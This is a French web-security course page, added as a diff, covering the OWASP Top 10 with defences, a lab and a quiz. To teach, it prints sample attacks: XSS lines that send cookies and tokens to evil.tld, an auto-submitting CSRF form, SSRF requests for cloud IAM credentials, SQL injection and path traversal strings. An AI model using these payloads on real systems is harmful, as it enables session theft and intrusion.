@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="fr" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Module 05 — Sécurité des applications web | CyberCours</title>
+<link rel="stylesheet" href="../assets/style.css">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🛡️</text></svg>">
+</head>
+<body data-root="../" data-module="05">
+<div id="scroll-fill"></div>
+
+<header class="topbar">
+  <button class="icon-btn menu-btn" id="menu-btn" aria-label="Ouvrir le menu">☰</button>
+  <a class="brand" href="../index.html"><span class="logo">🛡</span> CyberCours</a>
+  <span class="spacer"></span>
+  <div class="top-progress"><span id="top-progress-label">0%</span><div class="track"><div class="fill" id="top-progress-fill"></div></div></div>
+  <button class="icon-btn" id="theme-btn" aria-label="Changer de thème">☀</button>
+</header>
+
+<div class="layout">
+  <aside class="sidebar" id="sidebar"><div id="sidebar-nav"></div></aside>
+
+  <main class="content">
+    <article class="prose">
+      <p class="eyebrow">Module 05 · Technique</p>
+      <h1>Sécurité des applications web</h1>
+      <p class="lead">
+        Le web est la plus grande surface d'attaque du monde. Ce module parcourt
+        l'OWASP Top 10, montre comment fonctionnent les vulnérabilités majeures,
+        et surtout comment les corriger côté développeur.
+      </p>
+      <div class="meta">
+        <span class="chip tag">Technique</span>
+        <span class="chip">⏱ 70 min</span>
+        <span class="chip">Niveau intermédiaire</span>
+        <span class="chip">Lab inclus</span>
+      </div>
+
+      <h2>1. Rappel : le web est sans état</h2>
+      <p>HTTP ne conserve pas la session. Pour reconnaître un utilisateur, le serveur émet un <strong>cookie</strong> contenant un identifiant de session ; le navigateur le renvoie à chaque requête.</p>
+      <pre><code>POST /login HTTP/1.1
+Host: app.exemple.fr
+Content-Type: application/x-www-form-urlencoded
+
+email=alice%40exemple.fr&password=...
+
+HTTP/1.1 302 Found
+Set-Cookie: session=8f14e45f...; Secure; HttpOnly; SameSite=Lax; Path=/</code></pre>
+      <ul>
+        <li><code>Secure</code> — cookie envoyé uniquement en HTTPS.</li>
+        <li><code>HttpOnly</code> — inaccessible au JavaScript (protège du vol par XSS).</li>
+        <li><code>SameSite</code> — limite l'envoi cross-site (protège du CSRF).</li>
+      </ul>
+      <div class="callout note">
+        <span class="ico">🔐</span>
+        <div>
+          <span class="title">Deux notions à ne pas confondre</span>
+          <p><strong>Authentification</strong> = qui es-tu ? <strong>Autorisation</strong> = as-tu le droit ? La plupart des failles critiques sont des défauts d'<em>autorisation</em> : l'utilisateur est bien connecté, mais il accède à ce qui ne lui appartient pas.</p>
+        </div>
+      </div>
+
+      <h2>2. L'OWASP Top 10 (2021)</h2>
+      <table>
+        <thead><tr><th>#</th><th>Catégorie</th><th>Idée clé</th></tr></thead>
+        <tbody>
+          <tr><td>A01</td><td>Broken Access Control</td><td>Accès à des ressources non autorisées (IDOR, absence de contrôle côté serveur).</td></tr>
+          <tr><td>A02</td><td>Cryptographic Failures</td><td>Données sensibles mal chiffrées, algorithmes faibles, clés exposées.</td></tr>
+          <tr><td>A03</td><td>Injection</td><td>SQL, NoSQL, commande, LDAP : données interprétées comme du code.</td></tr>
+          <tr><td>A04</td><td>Insecure Design</td><td>Défaut de conception, pas d'implémentation.</td></tr>
+          <tr><td>A05</td><td>Security Misconfiguration</td><td>Défauts par défaut, debug activé, permissions trop larges.</td></tr>
+          <tr><td>A06</td><td>Vulnerable &amp; Outdated Components</td><td>Dépendances non patchées.</td></tr>
+          <tr><td>A07</td><td>Identification &amp; Authentication Failures</td><td>Brute force, sessions faibles, pas de MFA.</td></tr>
+          <tr><td>A08</td><td>Software &amp; Data Integrity Failures</td><td>Désérialisation non sûre, mises à jour non signées.</td></tr>
+          <tr><td>A09</td><td>Logging &amp; Monitoring Failures</td><td>Attaques invisibles faute de journaux.</td></tr>
+          <tr><td>A10</td><td>SSRF</td><td>Le serveur est forcé d'appeler une URL interne.</td></tr>
+        </tbody>
+      </table>
+
+      <h2>3. Injection SQL</h2>
+      <p>Le code concatène l'entrée utilisateur dans la requête :</p>
+      <pre><code>-- Code vulnérable (pseudo-code)
+query = "SELECT * FROM users WHERE email = '" + email + "' AND password = '" + pass + "'"</code></pre>
+      <p>Avec <code>' OR '1'='1' -- </code> comme e-mail, la requête devient :</p>
+      <pre><code>SELECT * FROM users WHERE email = '' OR '1'='1' -- ' AND password = '...'</code></pre>
+      <p>La condition est toujours vraie, le reste est commenté : connexion sans mot de passe. Variantes : <code>UNION SELECT</code> pour extraire d'autres tables, <em>blind</em> (booléen/temps) quand rien n'est affiché.</p>
+      <h3>La seule vraie défense : les requêtes préparées</h3>
+      <pre><code># Python / sqlite3
+cur.execute("SELECT * FROM users WHERE email = ? AND password_hash = ?", (email, h))
+
+# Node.js / pg
+await pool.query("SELECT * FROM users WHERE email = $1", [email])
+
+# PHP / PDO
+$stmt = $pdo->prepare("SELECT * FROM users WHERE email = ?");
+$stmt->execute([$email]);</code></pre>
+      <p>Compléments : validation du type, moindre privilège du compte base de données, ORM correctement utilisé (attention aux requêtes brutes), WAF en défense en profondeur (jamais en remplacement).</p>
+
+      <h2>4. XSS — Cross-Site Scripting</h2>
+      <p>L'attaquant injecte du JavaScript qui s'exécute dans le navigateur d'une victime.</p>
+      <table>
+        <thead><tr><th>Type</th><th>Mécanisme</th></tr></thead>
+        <tbody>
+          <tr><td><strong>Reflected</strong></td><td>Le payload vient de la requête et est renvoyé tel quel (lien piégé).</td></tr>
+          <tr><td><strong>Stored</strong></td><td>Le payload est stocké (commentaire, profil) et servi à tous les visiteurs.</td></tr>
+          <tr><td><strong>DOM-based</strong></td><td>Le JavaScript client écrit une donnée non sûre dans le DOM (<code>innerHTML</code>).</td></tr>
+        </tbody>
+      </table>
+      <pre><code>&lt;script&gt;fetch('https://evil.tld/?c='+document.cookie)&lt;/script&gt;
+&lt;img src=x onerror="fetch('https://evil.tld/?c='+localStorage.token)"&gt;</code></pre>
+      <h3>Défenses</h3>
+      <ul>
+        <li><strong>Échappement contextuel</strong> — HTML, attribut, URL, JavaScript ont des règles différentes. Utilise le moteur de template qui échappe par défaut (Jinja2, React, Twig…).</li>
+        <li><strong>Ne jamais utiliser <code>innerHTML</code></strong> avec des données utilisateur ; préférer <code>textContent</code>.</li>
+        <li><strong>Content-Security-Policy</strong> — restreint les sources de scripts :</li>
+      </ul>
+      <pre><code>Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'none'</code></pre>
+      <ul>
+        <li><code>HttpOnly</code> sur les cookies de session : même en cas de XSS, le cookie n'est pas lisible (mais l'attaquant peut agir au nom de la victime — d'où la CSP).</li>
+      </ul>
+
+      <h2>5. CSRF — Cross-Site Request Forgery</h2>
+      <p>Un site malveillant fait envoyer une requête authentifiée à ton insu :</p>
+      <pre><code>&lt;form action="https://banque.fr/virement" method="POST"&gt;
+  &lt;input name="iban" value="ATTAQUANT"&gt;
+  &lt;input name="montant" value="5000"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit()&lt;/script&gt;</code></pre>
+      <p>Le navigateur ajoute automatiquement les cookies de <code>banque.fr</code>.</p>
+      <h3>Défenses</h3>
+      <ul>
+        <li>Cookie <code>SameSite=Lax</code> (par défaut moderne) ou <code>Strict</code>.</li>
+        <li><strong>Jeton anti-CSRF</strong> unique par session/formulaire, vérifié côté serveur.</li>
+        <li>Vérifier l'en-tête <code>Origin</code> / <code>Referer</code> sur les actions sensibles.</li>
+        <li>Ne jamais effectuer d'action sensible en GET.</li>
+      </ul>
+
+      <h2>6. Contrôle d'accès défaillant (IDOR / BOLA)</h2>
+      <pre><code>GET /api/factures/1042   → 200 OK (ta facture)
+GET /api/factures/1043   → 200 OK (celle du voisin !)</code></pre>
+      <p>Le serveur vérifie que tu es connecté, mais pas que la ressource t'appartient. C'est la faille n°1 de l'OWASP Top 10 et la plus fréquente dans les API.</p>
+      <p><strong>Défense :</strong> contrôle d'autorisation <em>côté serveur</em> sur chaque objet, basé sur l'identité de session — jamais sur un identifiant fourni par le client. Refuser par défaut (<em>deny by default</em>).</p>
+
+      <h2>7. SSRF — Server-Side Request Forgery</h2>
+      <p>Une fonctionnalité qui va chercher une URL fournie par l'utilisateur (aperçu de lien, webhook, import d'image) peut être détournée vers le réseau interne :</p>
+      <pre><code>POST /api/preview  { "url": "http://169.254.169.254/latest/meta-data/iam/security-credentials/" }
+POST /api/preview  { "url": "http://127.0.0.1:6379/" }</code></pre>
+      <p>Sur un cloud, <code>169.254.169.254</code> est le service de métadonnées : mal protégé, il peut livrer des identifiants IAM.</p>
+      <p><strong>Défenses :</strong> liste blanche de domaines, résolution DNS puis vérification de l'IP (refuser les plages privées et link-local), blocage des redirections, IMDSv2 côté AWS, isolation réseau.</p>
+
+      <h2>8. Autres classiques</h2>
+      <table>
+        <thead><tr><th>Faille</th><th>Principe</th><th>Défense</th></tr></thead>
+        <tbody>
+          <tr><td>XXE</td><td>Entités XML externes lisant des fichiers locaux.</td><td>Désactiver les entités externes du parseur XML.</td></tr>
+          <tr><td>Path traversal</td><td><code>../../etc/passwd</code> dans un nom de fichier.</td><td>Normaliser, liste blanche, ne jamais concaténer un chemin.</td></tr>
+          <tr><td>Upload non restreint</td><td>Upload d'un <code>.php</code> exécuté par le serveur.</td><td>Vérifier type réel, renommer, stocker hors webroot, servir via CDN.</td></tr>
+          <tr><td>Désérialisation</td><td>Objet piégé exécutant du code.</td><td>Éviter, signer, utiliser du JSON et valider le schéma.</td></tr>
+          <tr><td>Open redirect</td><td><code>?next=https://evil.tld</code> après login.</td><td>Liste blanche de destinations.</td></tr>
+          <tr><td>Brute force / credential stuffing</td><td>Essais massifs d'identifiants.</td><td>Rate limiting, MFA, détection, CAPTCHA adaptatif.</td></tr>
+        </tbody>
+      </table>
+
+      <h2>9. En-têtes de sécurité</h2>
+      <pre><code>Strict-Transport-Security: max-age=31536000; includeSubDomains
+Content-Security-Policy: default-src 'self'; script-src 'self'
+X-Content-Type-Options: nosniff
+Referrer-Policy: strict-origin-when-cross-origin
+Permissions-Policy: camera=(), microphone=(), geolocation=()
+Cross-Origin-Opener-Policy: same-origin
+Cross-Origin-Resource-Policy: same-origin</code></pre>
+      <p>Vérifie-les sur <strong>securityheaders.com</strong> ou <strong>observatory.mozilla.org</strong>.</p>
+
+      <div class="callout warn">
+        <span class="ico">🧱</span>
+        <div>
+          <span class="title">Défense en profondeur</span>
+          <p>Aucune mesure unique ne suffit. Un WAF ne remplace pas des requêtes préparées ; une CSP ne remplace pas l'échappement. Empile les couches : validation, encodage, autorisation, en-têtes, surveillance.</p>
+        </div>
+      </div>
+
+      <div class="callout lab">
+        <span class="ico">🧪</span>
+        <div>
+          <span class="title">Lab — 3 heures</span>
+          <ol>
+            <li>Installe <strong>OWASP Juice Shop</strong> en Docker et résous les défis « Score Board » : XSS, SQLi, broken auth.</li>
+            <li>Sur <strong>PortSwigger Web Security Academy</strong>, fais les labs <em>Apprentice</em> : SQL injection, XSS reflected, CSRF, IDOR.</li>
+            <li>Installe <strong>DVWA</strong>, passe en difficulté « low » puis « medium », et compare les protections.</li>
+            <li>Utilise <strong>Burp Suite Community</strong> (ou ZAP) pour intercepter et modifier une requête.</li>
+          </ol>
+        </div>
+      </div>
+
+      <section class="quiz-section">
+        <h2>Quiz de validation</h2>
+
+        <div class="quiz" data-explain="Les requêtes préparées séparent le code des données : l'entrée n'est plus interprétée comme du SQL.">
+          <p class="quiz-q">1. Quelle est la meilleure défense contre l'injection SQL ?</p>
+          <button class="quiz-opt" data-correct="false">Échapper les guillemets</button>
+          <button class="quiz-opt" data-correct="true">Requêtes préparées / paramétrées</button>
+          <button class="quiz-opt" data-correct="false">Un WAF seul</button>
+          <button class="quiz-opt" data-correct="false">Masquer les erreurs SQL</button>
+          <p class="quiz-feedback"></p>
+        </div>
+
+        <div class="quiz" data-explain="IDOR : l'utilisateur change un identifiant et accède à la ressource d'autrui, faute de contrôle d'autorisation côté serveur.">
+          <p class="quiz-q">2. Changer <code>/facture/42</code> en <code>/facture/43</code> et voir la facture d'un autre relève de…</p>
+          <button class="quiz-opt" data-correct="false">XSS</button>
+          <button class="quiz-opt" data-correct="false">CSRF</button>
+          <button class="quiz-opt" data-correct="true">Broken Access Control (IDOR)</button>
+          <button class="quiz-opt" data-correct="false">SSRF</button>
+          <p class="quiz-feedback"></p>
+        </div>
+
+        <div class="quiz" data-explain="SameSite empêche le navigateur d'envoyer le cookie lors d'une requête cross-site, ce qui bloque le CSRF.">
+          <p class="quiz-q">3. Quel attribut de cookie limite le CSRF ?</p>
+          <button class="quiz-opt" data-correct="false">HttpOnly</button>
+          <button class="quiz-opt" data-correct="false">Secure</button>
+          <button class="quiz-opt" data-correct="true">SameSite</button>
+          <button class="quiz-opt" data-correct="false">Path</button>
+          <p class="quiz-feedback"></p>
+        </div>
+
+        <div class="quiz" data-explain="Une CSP restreint les sources de scripts et réduit fortement l'impact d'une XSS.">
+          <p class="quiz-q">4. Quel en-tête réduit l'impact d'une XSS ?</p>
+          <button class="quiz-opt" data-correct="false">Content-Type</button>
+          <button class="quiz-opt" data-correct="true">Content-Security-Policy</button>
+          <button class="quiz-opt" data-correct="false">Accept-Encoding</button>
+          <button class="quiz-opt" data-correct="false">Cache-Control</button>
+          <p class="quiz-feedback"></p>
+        </div>
+      </section>
+
+      <div class="callout tip">
+        <span class="ico">📌</span>
+        <div>
+          <span class="title">À retenir</span>
+          <ul>
+            <li>Ne jamais faire confiance aux entrées : valider, encoder, paramétrer.</li>
+            <li>L'autorisation se vérifie côté serveur, objet par objet.</li>
+            <li>XSS → échappement + CSP ; CSRF → SameSite + jeton ; SSRF → liste blanche.</li>
+            <li>La défense en profondeur est la norme, pas l'exception.</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="complete-bar">
+        <p>Module terminé ? Enregistre ta progression.</p>
+        <button class="btn primary" id="mark-done">Marquer ce module comme terminé</button>
+      </div>
+
+      <nav class="pager" id="pager"></nav>
+
+      <footer class="site-footer">
+        <span>CyberCours — module 05.</span>
+        <span><a href="../index.html">Accueil</a> · <a href="../labs.html">Labs</a></span>
+      </footer>
+    </article>
+  </main>
+</div>
+
+<script src="../assets/app.js"></script>
+</body>
+</html>
